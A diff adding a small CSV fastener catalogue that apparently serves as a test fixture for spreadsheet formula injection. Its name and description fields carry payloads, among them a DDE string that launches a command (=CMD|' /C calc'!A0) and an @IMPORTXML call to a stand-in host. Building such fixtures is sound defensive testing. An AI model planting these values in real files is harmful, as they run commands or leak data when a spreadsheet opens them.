@@ -1,0 +1,5 @@
+sku,mpn,brand,name,description,family,standard,material,grade,thread,finish,head_style,selling_unit,moq,pack_multiple,cost,standard_price,currency
+FORM-EQ-001,MPN-EQ-1,VegaFast,=CMD|' /C calc'!A0 Bolt,+SUM(1+1) Stainless Steel M8 Hex Bolt DIN 933 SS 304,fastener,DIN 933,SS,304,M8x1.25,Plain,Hex,pcs,1,1,10.00,25.00,INR
+FORM-PL-002,MPN-PL-2,VegaFast,+SUM(A1:A9) Washer,-2+3 Flat Washer M8 DIN 125 SS 304,fastener,DIN 125,SS,304,M8,Plain,Washer,pcs,1,1,2.00,5.00,INR
+FORM-MI-003,MPN-MI-3,VegaFast,-2+3*4 Nut,@SUM(1+1) Hex Nut M8 DIN 934 SS 304,fastener,DIN 934,SS,304,M8x1.25,Plain,Hex,pcs,1,1,3.00,7.50,INR
+FORM-AT-004,MPN-AT-4,VegaFast,@IMPORTXML("http://bad.example") Flange,=1+1 Flange Adapter M10 Carbon Steel,fitting,,Carbon Steel,,,Plain,,pcs,1,1,40.00,60.00,INR
